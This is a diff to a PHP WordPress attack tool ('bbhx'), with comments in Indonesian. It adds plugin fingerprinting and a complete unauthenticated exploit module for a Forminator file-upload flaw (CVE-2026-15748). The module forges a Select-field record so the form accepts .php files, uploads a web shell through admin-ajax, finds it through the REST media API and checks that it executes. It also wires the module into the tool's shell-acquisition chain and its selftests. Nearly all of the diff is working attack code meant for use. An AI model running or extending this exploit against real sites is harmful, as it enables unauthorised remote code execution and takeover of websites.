@@ -14,7 +14,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '2.1.0');
+define('BBHX_VERSION', '2.2.0');
 
 $G = [
     'color' => true,
@@ -197,6 +197,8 @@ function probe_plugin_slugs() {
     return [
         'wp-file-manager', 'simple-file-list', 'theme-file-manager', 'file-manager',
         'revslider', 'woocommerce', 'elementor', 'elementor-pro', 'pro-elements',
+        'forminator', 'ninja-forms', 'ninja-forms-uploads', 'acf', 'acf-extended',
+        'the-events-calendar', 'activitypub', 'gravityforms', 'wp-rocket',
         'contact-form-7', 'wordpress-seo',
         'wp-symposium', 'akismet', 'hello-dolly', 'classic-editor',
         'wp-fastest-cache', 'litespeed-cache', 'wordfence', 'updraftplus', 'jetpack',
@@ -212,6 +214,14 @@ function probe_plugin_statics($slug) {
         'wp-symposium'     => ['readme.txt'],
         'pro-elements'     => ['changelog.txt', 'license.txt', 'readme.txt'], // readme.txt 0 byte, changelog ada
         'elementor-pro'    => ['readme.txt', 'changelog.txt', 'license.txt'],
+        'forminator'       => ['readme.txt'],
+        'ninja-forms'      => ['readme.txt'],
+        'ninja-forms-uploads' => ['readme.txt'],
+        'acf-extended'     => ['readme.txt', 'changelog.txt'],
+        'the-events-calendar' => ['readme.txt', 'changelog.txt'],
+        'activitypub'      => ['readme.txt'],
+        'gravityforms'     => ['readme.txt'],
+        'wp-rocket'        => ['readme.txt'],
     ];
     return $map[$slug] ?? [];
 }
@@ -225,6 +235,7 @@ function probe_plugin_files($slug) {
         'wp-symposium'       => ['wp-symposium.php', 'server/php/index.php'],
         'pro-elements'       => ['pro-elements.php'],   // PRO Elements: readme.txt kosong, versi dari header file utama
         'elementor-pro'      => ['elementor-pro.php'],  // Elementor Pro
+        'forminator'         => ['forminator.php'],
     ];
     return $map[$slug] ?? [];
 }
@@ -252,6 +263,11 @@ function enum_plugins(Http $h, $homeBody) {
             // revslider premium: gak ada readme.txt; versi ada di release_log.txt
             $rl = $h->request($h->u('/wp-content/plugins/revslider/release_log.txt'));
             if ($rl['code'] === 200 && preg_match('/^\s*version\s+([0-9][0-9.]*)/mi', $rl['body'], $mm)) $version = $mm[1];
+        }
+        if ($s === 'forminator' && $readme && preg_match('/==\s*Changelog\s*==(.*)$/is', $r['body'], $cm)
+            && preg_match('/(?:^|\n)\s*=\s*([0-9][0-9.]*)\s*\(/', $cm[1], $vm)) {
+            // Stable tag di readme Forminator bisa basi (1.56.0 padahal isi 1.56.1) -> changelog teratas lebih akurat
+            $version = $vm[1];
         }
         // 1) file statis (readme/changelog/license/release_log) -> non-404 = plugin terpasang
         foreach (probe_plugin_statics($s) as $rel) {
@@ -425,6 +441,7 @@ function vuln_db() {
             ['slug' => 'wp-symposium',     'max' => '14.11',  'title' => 'UploadHandler arbitrary file upload (unauth)',          'cve' => 'CVE-2014-10021', 'type' => 'Upload -> RCE'],
             ['slug' => 'pro-elements',     'max' => '4.2.1',  'title' => 'Elementor Form File Upload: file kosong di index 0 bikin validasi return -> upload .php unauth', 'cve' => 'CVE-2026-32475', 'type' => 'Upload -> RCE'],
             ['slug' => 'elementor-pro',    'max' => '4.2.1',  'title' => 'Elementor Pro Form File Upload: file kosong di index 0 bikin validasi return -> upload .php unauth', 'cve' => 'CVE-2026-32475', 'type' => 'Upload -> RCE'],
+            ['slug' => 'forminator',       'max' => '1.56.1', 'title' => 'Forminator custom form: forged Select record -> upload .php unauth',                    'cve' => 'CVE-2026-15748', 'type' => 'Upload -> RCE'],
         ],
     ];
 }
@@ -853,7 +870,7 @@ function try_revslider(Http $h, $shellName) {
 //   uniqid() = sprintf('%08x%05x', sec, usec) dan selalu terjadi SEBELUM response diterima.
 
 /** ambil nilai atribut HTML (name="..." / name='...' / name=nilai) */
-function pe_attr($tag, $name, $default = null) {
+function bbhx_attr($tag, $name, $default = null) {
     if (!preg_match('/(?:\s|^)' . preg_quote($name, '/') . '\s*=\s*(?:"([^"]*)"|\'([^\']*)\'|([^\s"\'>]+))/i', $tag, $m)) return $default;
     $v = '';
     foreach ([1, 2, 3] as $i) {
@@ -863,12 +880,12 @@ function pe_attr($tag, $name, $default = null) {
 }
 
 /** atribut boolean (mis. required / checked / selected / multiple) */
-function pe_has_attr($tag, $name) {
+function bbhx_has_attr($tag, $name) {
     return (bool) preg_match('/(?:\s|^)' . preg_quote($name, '/') . '(?=[\s=\/>])/i', $tag);
 }
 
 /** nilai dummy yg masuk akal utk field non-file (biar validasi required field lain lolos) */
-function pe_dummy_value($type, $name, $current = '') {
+function bbhx_dummy_value($type, $name, $current = '') {
     if ($current !== '') return $current;
     $n = strtolower($name);
     if ($type === 'email' || strpos($n, 'email') !== false || strpos($n, 'mail') !== false) return 'bbhx@example.com';
@@ -890,14 +907,14 @@ function pe_parse_forms($html, $pageUrl) {
     $selectVals = [];
     if (preg_match_all('/<select\b([^>]*)>(.*?)<\/select>/is', $html, $sm, PREG_SET_ORDER)) {
         foreach ($sm as $s) {
-            $name = pe_attr('<select ' . $s[1] . '>', 'name');
+            $name = bbhx_attr('<select ' . $s[1] . '>', 'name');
             if ($name === null || $name === '') continue;
             $val = ''; $first = '';
             if (preg_match_all('/<option\b[^>]*>/i', $s[2], $om)) {
                 foreach ($om[0] as $otag) {
-                    $v = (string) pe_attr($otag, 'value', '');
+                    $v = (string) bbhx_attr($otag, 'value', '');
                     if ($first === '' && $v !== '') $first = $v;
-                    if (pe_has_attr($otag, 'selected')) { $val = $v; break; }
+                    if (bbhx_has_attr($otag, 'selected')) { $val = $v; break; }
                 }
             }
             $selectVals[$name] = $val !== '' ? $val : $first;
@@ -911,31 +928,31 @@ function pe_parse_forms($html, $pageUrl) {
         if (preg_match_all('/<(input|textarea|select)\b[^>]*>/i', $inner, $tm, PREG_SET_ORDER)) {
             foreach ($tm as $t) {
                 $tag = $t[0]; $kind = strtolower($t[1]);
-                $name = pe_attr($tag, 'name');
+                $name = bbhx_attr($tag, 'name');
                 if ($name === null || $name === '') continue;
-                if (in_array($name, ['post_id', 'form_id', 'queried_id'], true)) { $meta[$name] = (string) pe_attr($tag, 'value', ''); continue; }
+                if (in_array($name, ['post_id', 'form_id', 'queried_id'], true)) { $meta[$name] = (string) bbhx_attr($tag, 'value', ''); continue; }
                 if (!preg_match('/^form_fields\[([^\]]+)\]/', $name, $nm)) continue;
                 $id = $nm[1];
                 if ($kind === 'input') {
-                    $type = strtolower((string) pe_attr($tag, 'type', 'text'));
+                    $type = strtolower((string) bbhx_attr($tag, 'type', 'text'));
                     if ($type === 'file') {
-                        $uploads[] = ['field' => $id, 'required' => pe_has_attr($tag, 'required')];
+                        $uploads[] = ['field' => $id, 'required' => bbhx_has_attr($tag, 'required')];
                         continue;
                     }
                     if (in_array($type, ['submit', 'button', 'image', 'reset'], true)) continue;
-                    if (preg_match('/display\s*:\s*none/i', (string) pe_attr($tag, 'style', ''))) continue; // honeypot: jangan diisi
-                    if ($type === 'hidden') { if (!isset($fields[$name])) $fields[$name] = (string) pe_attr($tag, 'value', ''); continue; }
+                    if (preg_match('/display\s*:\s*none/i', (string) bbhx_attr($tag, 'style', ''))) continue; // honeypot: jangan diisi
+                    if ($type === 'hidden') { if (!isset($fields[$name])) $fields[$name] = (string) bbhx_attr($tag, 'value', ''); continue; }
                     if ($type === 'radio' || $type === 'checkbox') {
-                        $v = (string) pe_attr($tag, 'value', '1');
-                        if (!isset($fields[$name]) || pe_has_attr($tag, 'checked')) $fields[$name] = $v !== '' ? $v : '1';
+                        $v = (string) bbhx_attr($tag, 'value', '1');
+                        if (!isset($fields[$name]) || bbhx_has_attr($tag, 'checked')) $fields[$name] = $v !== '' ? $v : '1';
                         continue;
                     }
-                    $val = (string) pe_attr($tag, 'value', '');
-                    if (pe_has_attr($tag, 'required') || $val !== '') {
-                        if (!isset($fields[$name]) || $fields[$name] === '') $fields[$name] = pe_dummy_value($type, $name, $val);
+                    $val = (string) bbhx_attr($tag, 'value', '');
+                    if (bbhx_has_attr($tag, 'required') || $val !== '') {
+                        if (!isset($fields[$name]) || $fields[$name] === '') $fields[$name] = bbhx_dummy_value($type, $name, $val);
                     }
                 } elseif ($kind === 'textarea') {
-                    if (pe_has_attr($tag, 'required') && !isset($fields[$name])) $fields[$name] = 'bbhx';
+                    if (bbhx_has_attr($tag, 'required') && !isset($fields[$name])) $fields[$name] = 'bbhx';
                 } elseif (!isset($fields[$name]) && isset($selectVals[$name])) {
                     $fields[$name] = $selectVals[$name];
                 }
@@ -963,7 +980,7 @@ function pe_parse_forms($html, $pageUrl) {
 }
 
 /** fetch halaman sekali aja per URL (dipakai discovery form; bisa dipanggil beberapa modul) */
-function pe_fetch_page(Http $h, $url) {
+function bbhx_fetch_page(Http $h, $url) {
     static $cache = [];
     $key = (string) $url;
     if (!array_key_exists($key, $cache)) $cache[$key] = $h->request($key);
@@ -971,7 +988,7 @@ function pe_fetch_page(Http $h, $url) {
 }
 
 /** daftar URL halaman yg mungkin memuat form Elementor (home, REST pages/posts, link homepage, sitemap) */
-function pe_page_urls(Http $h, $max = 40) {
+function bbhx_page_urls(Http $h, $max = 40) {
     $urls = [];
     $add = function ($u) use (&$urls, $h, $max) {
         if (count($urls) >= $max) return;
@@ -998,7 +1015,7 @@ function pe_page_urls(Http $h, $max = 40) {
     }
     if (count($urls) <= 1) {
         // REST mati/diblok -> fallback: link internal di homepage + sitemap
-        $home = pe_fetch_page($h, $h->base . '/');
+        $home = bbhx_fetch_page($h, $h->base . '/');
         if (preg_match_all('/href=["\']([^"\']+)["\']/i', $home['body'], $m)) {
             foreach ($m[1] as $u) $add($u);
         }
@@ -1215,11 +1232,11 @@ function try_proelements(Http $h, $shellName, array $opts, $knownPatched = false
         info('--pe-alt aktif: coba upload biasa dgn ekstensi PHP alternatif (php8/php9/php10) yg mungkin diizinkan file_types admin...');
     }
 
-    $pages = pe_page_urls($h);
+    $pages = bbhx_page_urls($h);
     dbg('pro-elements: ' . count($pages) . ' halaman kandidat');
     $seen = []; $tried = 0; $reason = ''; $sawForm = false; $sawRequired = false;
     foreach ($pages as $pu) {
-        $r = pe_fetch_page($h, $pu);
+        $r = bbhx_fetch_page($h, $pu);
         if ($r['code'] !== 200) continue;
         foreach (pe_parse_forms($r['body'], $pu) as $c) {
             if ($c['post_id'] === '' || $c['form_id'] === '') continue;
@@ -1302,6 +1319,239 @@ function try_proelements(Http $h, $shellName, array $opts, $knownPatched = false
     if ($reason !== '') warn('pro-elements: ' . $reason);
     if (!$sawForm) warn('pro-elements: form Elementor dgn field File Upload tidak ketemu di ' . count($pages) . ' halaman');
     elseif ($sawRequired && !$alt) dim('field upload-nya required; CVE-2026-32475 butuh field File Upload non-required');
+    return null;
+}
+
+// ------------------------------------------------------------------ Forminator (CVE-2026-15748)
+/** required? di markup Forminator (data-required="true", class ...-required, atau atribut required) */
+function forminator_required($tag) {
+    if (bbhx_has_attr($tag, 'required')) return true;
+    $dr = bbhx_attr($tag, 'data-required');
+    if ($dr !== null) {
+        $dr = strtolower(trim((string) $dr));
+        if (!in_array($dr, ['', 'false', '0', 'no'], true)) return true;
+    }
+    $cls = (string) bbhx_attr($tag, 'class', '');
+    return (bool) preg_match('/(?:^|\s)[^\s]*required(?:\s|$)/i', $cls);
+}
+
+/** parse form custom Forminator dari HTML satu halaman (form_id, field upload, kandidat carrier Select, isian required) */
+function forminator_parse_forms($html, $pageUrl) {
+    $out = [];
+    if (!preg_match_all('/<form\b([^>]*)>(.*?)<\/form>/is', $html, $fm, PREG_SET_ORDER)) return $out;
+    foreach ($fm as $f) {
+        $a = $f[1]; $inner = $f[2]; $ftag = '<form ' . $a . '>';
+        $isForminator = preg_match('/\bforminator-(?:custom-form|module-\d+)\b/i', $a)
+            || has($inner, 'forminator_submit_form_custom-forms');
+        if (!$isForminator) continue;
+        $formId = (string) bbhx_attr($ftag, 'data-form-id', '');
+        if ($formId === '' && preg_match('/\bforminator-module-(\d+)\b/i', $a, $m)) $formId = $m[1];
+        if ($formId === '' || !ctype_digit($formId)) continue;
+
+        // select + nilai default (opsi selected / opsi pertama)
+        $selects = []; $carriers = [];
+        if (preg_match_all('/<select\b([^>]*)>(.*?)<\/select>/is', $inner, $sm, PREG_SET_ORDER)) {
+            foreach ($sm as $s) {
+                $stag = '<select ' . $s[1] . '>';
+                $name = (string) bbhx_attr($stag, 'name', '');
+                if ($name === '') continue;
+                $val = ''; $first = '';
+                if (preg_match_all('/<option\b([^>]*)>/i', $s[2], $om, PREG_SET_ORDER)) {
+                    foreach ($om as $o) {
+                        $otag = '<option ' . $o[1] . '>';
+                        $v = (string) bbhx_attr($otag, 'value', '');
+                        if ($first === '' && $v !== '') $first = $v;
+                        if (bbhx_has_attr($otag, 'selected')) { $val = $v; break; }
+                    }
+                }
+                $selects[$name] = $val !== '' ? $val : $first;
+                if (!bbhx_has_attr($stag, 'multiple') && !bbhx_has_attr($stag, 'disabled') && !preg_match('/\[\]$/', $name)) {
+                    $carriers[] = $name;
+                }
+            }
+        }
+
+        $hidden = []; $values = []; $uploads = [];
+        if (preg_match_all('/<(input|textarea)\b([^>]*)>/i', $inner, $tm, PREG_SET_ORDER)) {
+            foreach ($tm as $t) {
+                $kind = strtolower($t[1]); $tag = '<' . $kind . ' ' . $t[2] . '>';
+                $name = bbhx_attr($tag, 'name');
+                if ($name === null || $name === '') continue;
+                $type = $kind === 'textarea' ? 'textarea' : strtolower((string) bbhx_attr($tag, 'type', 'text'));
+                if ($type === 'file') { $uploads[$name] = true; continue; }
+                if (in_array($type, ['submit', 'button', 'image', 'reset'], true)) continue;
+                if (bbhx_has_attr($tag, 'disabled')) continue;
+                if ($type === 'hidden') { $hidden[$name] = (string) bbhx_attr($tag, 'value', ''); continue; }
+                if (preg_match('/^input_\d+$/', $name)) continue; // honeypot Forminator: jangan diisi
+                $val = (string) bbhx_attr($tag, 'value', '');
+                if ($type === 'radio' || $type === 'checkbox') {
+                    $v = $val !== '' ? $val : '1';
+                    if (!isset($values[$name]) || bbhx_has_attr($tag, 'checked')) $values[$name] = $v;
+                    continue;
+                }
+                if (!isset($values[$name])) $values[$name] = '';
+                if ($val !== '') $values[$name] = $val;
+                elseif ($values[$name] === '' && forminator_required($tag)) $values[$name] = bbhx_dummy_value($type, $name);
+            }
+        }
+        foreach ($selects as $n => $v) { if (!isset($values[$n]) || $values[$n] === '') $values[$n] = $v; }
+
+        $action = $hidden['action'] ?? 'forminator_submit_form_custom-forms';
+        if ($action !== 'forminator_submit_form_custom-forms') continue;
+        // carrier forged record: utamakan select-N
+        $carrier = '';
+        foreach ($carriers as $cn) { if (preg_match('/^select-\d+$/', $cn)) { $carrier = $cn; break; } }
+        if ($carrier === '' && $carriers) $carrier = $carriers[0];
+
+        $out[] = [
+            'page' => $pageUrl, 'form_id' => $formId, 'action' => $action,
+            'form_type' => $hidden['form_type'] ?? 'default',
+            'render_id' => $hidden['render_id'] ?? '0',
+            'page_id' => $hidden['page_id'] ?? '',
+            'current_url' => $hidden['current_url'] ?? $pageUrl,
+            'nonce' => $hidden['forminator_nonce'] ?? '',
+            'hidden' => $hidden,
+            'values' => $values,
+            'uploads' => array_keys($uploads),
+            'carrier' => $carrier,
+        ];
+    }
+    return $out;
+}
+
+function forminator_get_nonce(Http $h, $formId) {
+    $r = $h->request($h->u('/wp-admin/admin-ajax.php'), ['action' => 'forminator_get_nonce', 'form_id' => (string) $formId]);
+    $j = json_decode((string) $r['body'], true);
+    if (is_array($j) && !empty($j['success']) && isset($j['data']) && is_string($j['data']) && trim($j['data']) !== '') return trim($j['data']);
+    return '';
+}
+
+function forminator_media_urls(Http $h, $search) {
+    $urls = [];
+    foreach (['/?rest_route=/wp/v2/media', '/wp-json/wp/v2/media'] as $ep) {
+        $qs = ($search !== '' ? 'search=' . rawurlencode($search) . '&' : '') . 'per_page=50&_fields=id,source_url';
+        $r = $h->request($h->u($ep) . (has($ep, '?') ? '&' : '?') . $qs);
+        if ($r['code'] !== 200) continue;
+        $j = json_decode((string) $r['body'], true);
+        if (!is_array($j)) continue;
+        foreach ($j as $it) {
+            if (!empty($it['source_url']) && is_string($it['source_url'])) $urls[] = $it['source_url'];
+        }
+        if ($urls) break;
+    }
+    return $urls;
+}
+
+/** cari attachment hasil upload forged (nama file = <random12>-<outName>), prioritas yg di /forminator/ */
+function forminator_find_uploads(Http $h, $baseName, $outName) {
+    $suffix = '-' . $outName;
+    $lists = [forminator_media_urls($h, $baseName)];
+    if (empty($lists[0])) $lists[] = forminator_media_urls($h, '');
+    $pref = []; $other = [];
+    foreach ($lists as $urls) {
+        foreach ($urls as $u) {
+            $path = (string) parse_url($u, PHP_URL_PATH);
+            $base = basename($path !== '' ? $path : $u);
+            if (strlen($base) <= strlen($suffix) || substr($base, -strlen($suffix)) !== $suffix) continue;
+            if (stripos($u, '/forminator/') !== false) $pref[$u] = true;
+            else $other[$u] = true;
+        }
+    }
+    return array_merge(array_keys($pref), array_keys($other));
+}
+
+/**
+ * Modul unauth Forminator custom form (CVE-2026-15748, <= 1.56.1).
+ * Forged Select record (field_type=upload + additional-type regex ph(p)) -> upload .php tanpa auth;
+ * URL file dicari lewat REST media (attachment karena field_array[use_library]=1).
+ */
+function try_forminator(Http $h, $shellName, $knownPatched = false) {
+    if (!class_exists('CURLStringFile')) { warn('forminator: butuh PHP 8.1+ (CURLStringFile tidak tersedia)'); return null; }
+    $baseName = preg_replace('/[^A-Za-z0-9._-]/', '', (string) pathinfo($shellName, PATHINFO_FILENAME));
+    if ($baseName === '' || $baseName === '.') $baseName = 'bbhx';
+    $outName = $baseName . '.php';
+    if ($knownPatched) {
+        warn('forminator terdeteksi versi > 1.56.1 -> sudah ditambal utk CVE-2026-15748 (unauth upload via forged Select record)');
+        return null;
+    }
+    $payload = local_shell_file();
+    $png = base64_decode('iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8DwHwAFAAH/q842iQAAAABJRU5ErkJggg==');
+    $pages = bbhx_page_urls($h);
+    dbg('forminator: ' . count($pages) . ' halaman kandidat');
+    $seen = []; $tried = 0; $reason = ''; $sawForm = false; $sawUpload = false; $sawSelect = false;
+    foreach ($pages as $pu) {
+        $r = bbhx_fetch_page($h, $pu);
+        if ($r['code'] !== 200) continue;
+        foreach (forminator_parse_forms($r['body'], $pu) as $c) {
+            $fid = $c['form_id'];
+            if (isset($seen[$fid])) continue;
+            $seen[$fid] = true; $sawForm = true;
+            if ($tried >= 8) break 2;
+            if (!$c['uploads']) { $reason = 'form ' . $fid . ' gak punya field Upload'; continue; }
+            $sawUpload = true;
+            if ($c['carrier'] === '') { $reason = 'form ' . $fid . ' gak punya field Select (carrier forged record)'; continue; }
+            $sawSelect = true;
+            $tried++;
+            $nonce = $c['nonce'] !== '' ? $c['nonce'] : forminator_get_nonce($h, $fid);
+            if ($nonce === '') { $reason = 'form ' . $fid . ': nonce gak ketemu'; dim($reason); continue; }
+
+            $post = [];
+            foreach ($c['hidden'] as $k => $v) { if ($k !== 'forminator_nonce') $post[$k] = $v; }
+            $post['action'] = $c['action'];
+            $post['form_id'] = $fid;
+            $post['form_type'] = $c['form_type'];
+            $post['render_id'] = $c['render_id'];
+            $post['forminator_nonce'] = $nonce;
+            if ($c['page_id'] !== '') $post['page_id'] = $c['page_id'];
+            if ($c['current_url'] !== '') $post['current_url'] = $c['current_url'];
+            foreach ($c['values'] as $k => $v) {
+                if ($k === $c['carrier']) continue;
+                if (in_array($k, $c['uploads'], true)) continue;
+                $post[$k] = $v;
+            }
+            $car = $c['carrier'];
+            $post[$car . '[return]'] = '1';
+            $post[$car . '[name]'] = 'bbhxpwn';
+            $post[$car . '[field_type]'] = 'upload';
+            $post[$car . '[field_array][element_id]'] = 'bbhxpwn';
+            $post[$car . '[field_array][file-type]'] = 'single';
+            $post[$car . '[field_array][upload-method]'] = 'single';
+            $post[$car . '[field_array][custom-files]'] = '1';
+            $post[$car . '[field_array][filetypes][0]'] = 'jpg';
+            $post[$car . '[field_array][additional-type]'] = 'ph(p)|text/x-php';
+            $post[$car . '[field_array][use_library]'] = '1';
+            foreach ($c['uploads'] as $uf) $post[$uf] = new CURLStringFile($png, 'placeholder.png', 'image/png');
+            $post['bbhxpwn'] = new CURLFile($payload, 'text/x-php', $outName);
+
+            info('coba form Forminator: form_id=' . $fid . ' carrier=' . $car . ' upload=' . implode(',', $c['uploads']) . ' @ ' . $pu);
+            $resp = $h->request($h->u('/wp-admin/admin-ajax.php'), $post);
+            $j = json_decode((string) $resp['body'], true);
+            if (!is_array($j) || empty($j['success'])) {
+                $msg = is_array($j) ? json_encode($j['data'] ?? $j, JSON_UNESCAPED_UNICODE) : substr(trim(strip_tags((string) $resp['body'])), 0, 160);
+                $reason = 'form ' . $fid . ': submit ditolak: ' . substr((string) $msg, 0, 180);
+                dim($reason);
+                continue;
+            }
+            ok('Forminator submit sukses (form ' . $fid . ') -> cari file di REST media...');
+            $cands = forminator_find_uploads($h, $baseName, $outName);
+            if (!$cands) {
+                $reason = 'form ' . $fid . ': submit sukses tapi file gak ketemu via REST media (REST diblok / form pakai payment / upload tmp)';
+                dim($reason);
+                continue;
+            }
+            foreach ($cands as $cu) {
+                if (verify_shell($h, $cu)) return $cu;
+            }
+            $reason = 'form ' . $fid . ': file ketemu di media tapi tidak dieksekusi sbg PHP: ' . $cands[0];
+            warn($reason);
+            dim('server mungkin blokir eksekusi PHP di wp-content/uploads (mis. .htaccess/nginx)');
+            return null;
+        }
+    }
+    if ($reason !== '') warn('forminator: ' . $reason);
+    if (!$sawForm) warn('forminator: form custom Forminator gak ketemu di ' . count($pages) . ' halaman');
+    elseif (!$sawUpload) dim('form Forminator ketemu tapi gak ada field Upload');
+    elseif (!$sawSelect) dim('form Forminator ketemu tapi gak ada field Select (butuh utk forged record)');
     return null;
 }
 
@@ -1531,6 +1781,12 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
              return try_proelements($h, $shellName, $opts, $v !== null && version_compare($v, '4.2.1', '>'));
          },
          'hint' => 'butuh halaman published + Form widget + field File Upload non-required (versi <= 4.2.1)'],
+        ['slug' => 'forminator', 'type' => 'forminator (CVE-2026-15748 forged upload)',
+         'fn' => function () use ($h, $shellName, $recon) {
+             $v = $recon['plugins']['forminator']['version'] ?? null;
+             return try_forminator($h, $shellName, $v !== null && version_compare($v, '1.56.1', '>'));
+         },
+         'hint' => 'butuh halaman form custom Forminator punya field Upload + Select (versi <= 1.56.1)'],
     ];
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
@@ -1759,7 +2015,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro) ATAU kredensial (-U/-P)');
+        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -1877,6 +2133,7 @@ function cmd_selftest() {
         'wp-symposium'     => ['version' => '14.11'],
         'pro-elements'     => ['version' => '4.2.1'],
         'elementor-pro'    => ['version' => '4.2.1'],
+        'forminator'       => ['version' => '1.56.1'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
@@ -1887,7 +2144,13 @@ function cmd_selftest() {
     (in_array('pro-elements', $peSlugs) && in_array('elementor-pro', $peSlugs) && empty($peSafe))
         ? ok('vuln: pro-elements/elementor-pro 4.2.1 kena, 4.2.2/4.4.2 tidak (patched)')
         : bad('vuln: pro-elements/elementor-pro matching versi salah');
-    // 10) pe_attr / pe_has_attr / pe_parse_forms
+    // 9b) forminator: 1.56.1 kena, 1.56.2 patched
+    $fmHits = array_column(vuln_hits(['forminator' => ['version' => '1.56.1']], null), 'slug');
+    $fmSafe = vuln_hits(['forminator' => ['version' => '1.56.2']], null);
+    (in_array('forminator', $fmHits) && empty($fmSafe))
+        ? ok('vuln: forminator 1.56.1 kena, 1.56.2 tidak (patched)')
+        : bad('vuln: forminator matching versi salah');
+    // 10) bbhx_attr / bbhx_has_attr / pe_parse_forms
     $fixture = '<form class="elementor-form" method="post">'
         . '<input type="hidden" name="post_id" value="12"/>'
         . '<input type="hidden" name="form_id" value="ee55ff66"/>'
@@ -1913,6 +2176,31 @@ function cmd_selftest() {
         && !isset($parsed[0]['post']['form_fields[hp]'])
         && ($parsed[1]['upload_required'] ?? false) === true;
     $okA ? ok('pe_parse_forms OK (2 form, honeypot di-skip, required ke-flag)') : bad('pe_parse_forms: ' . json_encode($parsed));
+    // 10b) forminator_parse_forms: form_id, upload, carrier Select, required dummy, honeypot skip
+    $fmHtml = '<form id="forminator-module-77" class="forminator-ui forminator-custom-form" data-form-id="77">'
+        . '<input type="file" name="upload-1" class="forminator-input-file">'
+        . '<select name="select-1" data-required="true"><option value="a">A</option><option value="b" selected>B</option></select>'
+        . '<input type="text" name="text-1" data-required="true" value="">'
+        . '<input type="email" name="email-1" data-required="true" value="">'
+        . '<input type="text" name="input_3" value="">'
+        . '<input type="hidden" name="forminator_nonce" value="abc123">'
+        . '<input type="hidden" name="form_id" value="77">'
+        . '<input type="hidden" name="form_type" value="default">'
+        . '<input type="hidden" name="render_id" value="0">'
+        . '<input type="hidden" name="action" value="forminator_submit_form_custom-forms">'
+        . '</form>';
+    $fmp = forminator_parse_forms($fmHtml, 'http://x/fm');
+    $okFm = count($fmp) === 1
+        && ($fmp[0]['form_id'] ?? '') === '77'
+        && ($fmp[0]['carrier'] ?? '') === 'select-1'
+        && ($fmp[0]['uploads'] ?? []) === ['upload-1']
+        && ($fmp[0]['nonce'] ?? '') === 'abc123'
+        && ($fmp[0]['values']['select-1'] ?? '') === 'b'
+        && ($fmp[0]['values']['text-1'] ?? '') === 'bbhx'
+        && ($fmp[0]['values']['email-1'] ?? '') === 'bbhx@example.com'
+        && !isset($fmp[0]['values']['input_3']);
+    $okFm ? ok('forminator_parse_forms OK (carrier select-1, required keisi, honeypot di-skip)')
+          : bad('forminator_parse_forms: ' . json_encode($fmp));
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
     $hex = pe_us_hex($us);
